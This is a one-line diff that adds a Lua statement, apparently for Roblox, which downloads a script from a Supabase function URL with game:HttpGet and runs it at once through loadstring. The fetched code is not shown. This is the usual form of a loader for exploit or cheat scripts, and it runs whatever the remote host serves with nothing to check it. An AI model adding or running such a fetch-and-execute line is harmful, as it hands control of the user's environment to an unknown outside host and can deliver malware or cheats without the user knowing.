@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://nrabkcsqksxdnuxgunnb.supabase.co/functions/v1/serve-script/6b0f9d69-6a79-44b3-b304-5b3ee908495f"))()
